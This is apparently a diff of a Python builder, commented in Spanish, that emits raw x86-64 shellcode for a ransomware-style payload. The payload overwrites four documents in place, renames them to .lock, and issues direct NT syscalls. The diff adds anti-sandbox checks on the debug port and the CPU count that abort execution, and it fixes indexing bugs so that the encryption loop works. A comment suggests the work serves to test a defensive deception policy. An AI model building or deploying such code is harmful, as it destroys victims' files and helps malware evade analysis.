@@ -41,7 +41,8 @@ SYS = {}
 
 NAMES = [("doc0.txt", "doc0.txt.lock"), ("doc1.txt", "doc1.txt.lock"),
          ("doc2.txt", "doc2.txt.lock"), ("doc3.txt", "doc3.txt.lock")]
-MSG = b"daVE/ransom: 4 documentos cifrados y renombrados\n"
+MSG   = b"daVE/ransom: 4 documentos cifrados y renombrados\n"
+MSG_NO = b"daVE/ransom: entorno sospechoso - no ejecuto el payload\n"
 
 # Marco de pila (rsp tras el `sub`)
 F_ARGS = 0x20          # argumentos 5..12 de las llamadas
@@ -52,7 +53,13 @@ F_FH   = 0xB0          # FileHandle
 F_OFF  = 0xB8          # ByteOffset = 0
 F_BUF  = 0xC0          # buffer de lectura (64)
 F_REN  = 0x100         # FILE_RENAME_INFORMATION (20 + nombre)
+F_PORT = 0x180         # ProcessDebugPort
+F_SBI  = 0x190         # SYSTEM_BASIC_INFORMATION (64)
 FRAME  = 0x200
+
+PROCESS_DEBUG_PORT       = 7
+SYSTEM_BASIC_INFORMATION = 0
+SBI_NPROC_OFF            = 56    # um/winternl.h:318 · 24 + 4*8
 
 def u32(v): return struct.pack("<I", v & 0xFFFFFFFF)
 def u64(v): return struct.pack("<Q", v & 0xFFFFFFFFFFFFFFFF)
@@ -103,13 +110,48 @@ def build(sysnos):
     a.e(b"\x48\x81\xEC" + u32(FRAME))          # sub rsp, FRAME
     a.e(b"\x48\x89\xCB")                        # mov rbx,rcx
     a.e(b"\x45\x31\xE4")                        # xor r12d,r12d   · indice
+    # r14 = DESPLAZAMIENTO EN BYTES dentro de la tabla, no el indice.
+    #
+    # El SIB de x86 solo escala por 1, 2, 4 u 8 · no hay *32.  La primera
+    # version usaba `[r13+r12*8]` creyendo que indexaba entradas de 32 bytes:
+    # leia el puntero de la entrada 0 para i=0, y despues los CAMPOS de la
+    # entrada 0 como si fueran entradas.  No habria fallado en el primer
+    # documento, que es lo peor: habria "funcionado" una vuelta.
+    a.e(b"\x4D\x31\xF6")                        # xor r14,r14
     a.e(b"\x49\xBD" + u64(0))                   # movabs r13, TABLA (se parchea)
     tabla_at = len(a.c) - 8
 
+    # ── PRIMERO, EL RECONOCIMIENTO ───────────────────────────────────────
+    # Un cifrador de mercado no empieza cifrando: primero mira donde cayo.
+    # Si huele a sandbox, se va sin tocar nada — y entonces no hay nada que
+    # analizar.  Eso es lo que la politica de deception tiene que desviar.
+    #
+    # NtQueryInformationProcess(-1, ProcessDebugPort, &port, 8, NULL)
+    mov_rsp_imm64(a, F_PORT, 0)
+    mov_rsp_imm64(a, 0x20, 0)
+    a.e(b"\x48\xC7\xC1\xFF\xFF\xFF\xFF")                # mov rcx,-1
+    a.e(b"\x48\xC7\xC2" + u32(PROCESS_DEBUG_PORT))       # mov rdx,7
+    lea_rsp(a, 8, F_PORT)                                  # r8 = &port
+    a.e(b"\x41\xB9" + u32(8))                             # mov r9d,8
+    syscall_n(a, sysnos["NtQueryInformationProcess"])
+
+    # NtQuerySystemInformation(SystemBasicInformation, &sbi, 64, NULL)
+    a.e(b"\x48\xC7\xC1" + u32(SYSTEM_BASIC_INFORMATION))  # mov rcx,0
+    lea_rsp(a, 2, F_SBI)                                   # rdx = &sbi
+    a.e(b"\x41\xB8" + u32(64))                            # mov r8d,64
+    a.e(b"\x45\x31\xC9")                                  # xor r9d,r9d
+    syscall_n(a, sysnos["NtQuerySystemInformation"])
+
+    a.e(b"\x48\x83\xBC\x24" + u32(F_PORT) + b"\x00")     # cmpq [rsp+F_PORT],0
+    a.rel(b"\x0F\x85", 6, "aborta")                        # jne aborta
+    a.e(b"\x0F\xB6\x84\x24" + u32(F_SBI + SBI_NPROC_OFF)) # movzbl nproc,eax
+    a.e(b"\x83\xF8\x02")                                  # cmp eax,2
+    a.rel(b"\x0F\x8C", 6, "aborta")                        # jl aborta
+
     a.L("loop")
-    # rsi = nombre, r15 = largo en bytes  ·  [r13 + r12*32]
-    a.e(b"\x4B\x8B\x74\xE5\x00")                # mov rsi,[r13+r12*8*4+0]
-    a.e(b"\x4F\x8B\x7C\xE5\x08")                # mov r15,[r13+r12*32+8]
+    # rsi = nombre, r15 = largo en bytes  ·  [r13 + r14]
+    a.e(b"\x4B\x8B\x74\x35\x00")                # mov rsi,[r13+r14+0]   nombre
+    a.e(b"\x4F\x8B\x7C\x35\x08")                # mov r15,[r13+r14+8]   largo
 
     # UNICODE_STRING en rsp+F_US · Length y MaximumLength en BYTES
     a.e(b"\x66\x44\x89\xBC\x24" + u32(F_US))        # mov [rsp+F_US], r15w
@@ -134,11 +176,17 @@ def build(sysnos):
     a.e(b"\x85\xC0")                                # test eax,eax
     a.rel(b"\x0F\x85", 6, "siguiente")              # jnz siguiente
 
-    mov_reg_rsp(a, 14, F_FH)                        # r14 = FileHandle
+    # El handle del archivo va en rbp, NO en r14.
+    #
+    # r14 pasó a llevar el desplazamiento en la tabla al arreglar el SIB, y la
+    # version anterior lo pisaba aqui con el handle: la primera vuelta
+    # funcionaba y la segunda leia la tabla desde una direccion que era un
+    # HANDLE.  Otra vez el mismo defecto — un registro con dos significados.
+    a.e(b"\x48\x8B\xAC\x24" + u32(F_FH))            # mov rbp,[rsp+F_FH]
     mov_rsp_imm64(a, F_OFF, 0)                      # ByteOffset = 0
 
     # NtReadFile(r14,0,0,0,&IOSB,&BUF,64,&OFF,0)
-    a.e(b"\x4C\x89\xF1")                            # mov rcx,r14
+    a.e(b"\x48\x89\xE9")                            # mov rcx,rbp  (handle)
     a.e(b"\x31\xD2\x45\x31\xC0\x45\x31\xC9")        # xor edx / r8d / r9d
     lea_rsp(a, 0, F_IOSB); mov_rsp_reg(a, 0x20, 0)
     lea_rsp(a, 0, F_BUF);  mov_rsp_reg(a, 0x28, 0)
@@ -160,7 +208,7 @@ def build(sysnos):
 
     # NtWriteFile(r14,0,0,0,&IOSB,&BUF,len,&OFF,0) · SOBREESCRIBE EN EL SITIO
     mov_rsp_reg(a, 0x30, 1)                         # mov [rsp+0x30],rcx (len)
-    a.e(b"\x4C\x89\xF1")                            # mov rcx,r14
+    a.e(b"\x48\x89\xE9")                            # mov rcx,rbp  (handle)
     a.e(b"\x31\xD2\x45\x31\xC0\x45\x31\xC9")
     lea_rsp(a, 0, F_IOSB); mov_rsp_reg(a, 0x20, 0)
     lea_rsp(a, 0, F_BUF);  mov_rsp_reg(a, 0x28, 0)
@@ -170,8 +218,8 @@ def build(sysnos):
     syscall_n(a, sysnos["NtWriteFile"])
 
     # FILE_RENAME_INFORMATION en rsp+F_REN · nombre nuevo desde la tabla
-    a.e(b"\x4B\x8B\x74\xE5\x10")                    # mov rsi,[r13+r12*32+16]
-    a.e(b"\x4F\x8B\x7C\xE5\x18")                    # mov r15,[r13+r12*32+24]
+    a.e(b"\x4B\x8B\x74\x35\x10")                    # mov rsi,[r13+r14+16]
+    a.e(b"\x4F\x8B\x7C\x35\x18")                    # mov r15,[r13+r14+24]
     mov_rsp_imm64(a, F_REN, 0)
     mov_rsp_imm64(a, F_REN + 8, 0)
     a.e(b"\x44\x89\xBC\x24" + u32(F_REN + 16))      # mov [rsp+F_REN+16],r15d
@@ -180,29 +228,38 @@ def build(sysnos):
     a.e(b"\xF3\xA4")                                # rep movsb
 
     # NtSetInformationFile(r14,&IOSB,&REN,20+len,FileRenameInformation=10)
-    a.e(b"\x4C\x89\xF1")                            # mov rcx,r14
+    a.e(b"\x48\x89\xE9")                            # mov rcx,rbp  (handle)
     lea_rsp(a, 2, F_IOSB)                           # rdx = &IOSB
     lea_rsp(a, 8, F_REN)                            # r8  = &REN
     a.e(b"\x49\x8D\x4F\x14")                        # lea rcx,[r15+20]  (ojo: rcx)
     a.e(b"\x49\x89\xC9")                            # mov r9,rcx        (largo)
-    a.e(b"\x4C\x89\xF1")                            # mov rcx,r14  (restaurar rcx)
+    a.e(b"\x48\x89\xE9")                            # mov rcx,rbp  (handle)  (restaurar rcx)
     mov_rsp_imm64(a, 0x20, 10)                      # FileRenameInformation
     syscall_n(a, sysnos["NtSetInformationFile"])
 
     # NtClose(r14)
-    a.e(b"\x4C\x89\xF1")
+    a.e(b"\x48\x89\xE9")
     syscall_n(a, sysnos["NtClose"])
 
     a.L("siguiente")
     a.e(b"\x49\xFF\xC4")                            # inc r12
+    a.e(b"\x49\x83\xC6\x20")                        # add r14,32
     a.e(b"\x49\x83\xFC\x04")                        # cmp r12,4
     a.rel(b"\x0F\x8C", 6, "loop")                   # jl loop
 
     # --- informe por consola ---
-    lea_rsp(a, 0, F_IOSB); mov_rsp_reg(a, 0x20, 0)
     a.e(b"\x48\xBE" + u64(0)); msg_at = len(a.c) - 8   # movabs rsi, MSG
+    a.e(b"\xBA" + u32(len(MSG)))                        # mov edx,len
+    a.rel(b"\xE9", 5, "emitir")
+
+    a.L("aborta")
+    a.e(b"\x48\xBE" + u64(0)); msgno_at = len(a.c) - 8 # movabs rsi, MSG_NO
+    a.e(b"\xBA" + u32(len(MSG_NO)))
+
+    a.L("emitir")
+    mov_rsp_reg(a, 0x30, 2)                             # largo -> arg7
+    lea_rsp(a, 0, F_IOSB); mov_rsp_reg(a, 0x20, 0)
     mov_rsp_reg(a, 0x28, 6)
-    mov_rsp_imm64(a, 0x30, len(MSG))
     mov_rsp_imm64(a, 0x38, 0)
     mov_rsp_imm64(a, 0x40, 0)
     a.e(b"\x48\x89\xD9")                            # mov rcx,rbx
@@ -230,6 +287,8 @@ def build(sysnos):
         while len(a.c) % 8: a.e(b"\x00")
         name_offs.append((o1, len(old) * 2, o2, len(new) * 2))
     msg_off = len(a.c); a.e(MSG)
+    while len(a.c) % 8: a.e(b"\x00")
+    msgno_off = len(a.c); a.e(MSG_NO)
 
     code = bytearray(a.resolve())
     va = IMAGE_BASE + TEXT_RVA
@@ -244,6 +303,7 @@ def build(sysnos):
         code[b+24:b+32] = u64(l2)
     code[tabla_at:tabla_at+8] = u64(va + tabla_off)
     code[msg_at:msg_at+8] = u64(va + msg_off)
+    code[msgno_at:msgno_at+8] = u64(va + msgno_off)
     return bytes(code)
 
 def main():
@@ -255,7 +315,8 @@ def main():
     tbl = dict((m.group(2), int(m.group(1)))
                for m in re.finditer(r'\{\s*(\d+),\s*"(\w+)"\s*\}', open(src).read()))
     need = ["NtCreateFile","NtReadFile","NtWriteFile","NtSetInformationFile",
-            "NtClose","NtTerminateProcess"]
+            "NtClose","NtTerminateProcess","NtQueryInformationProcess",
+            "NtQuerySystemInformation"]
     for n in need:
         if n not in tbl: print("falta %s en la tabla de syscalls" % n); return 1
     code = build(tbl)
